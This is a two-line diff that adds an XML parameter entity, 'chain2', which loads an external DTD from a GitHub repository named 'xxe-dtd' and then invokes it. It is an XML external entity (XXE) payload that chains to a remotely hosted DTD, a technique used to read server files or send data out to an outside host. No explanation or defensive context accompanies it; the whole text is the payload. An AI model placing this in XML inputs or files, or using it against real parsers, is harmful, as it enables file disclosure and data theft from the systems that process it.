@@ -1,0 +1,2 @@
+<!ENTITY % chain2 SYSTEM "https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/chain2.dtd">
+%chain2;
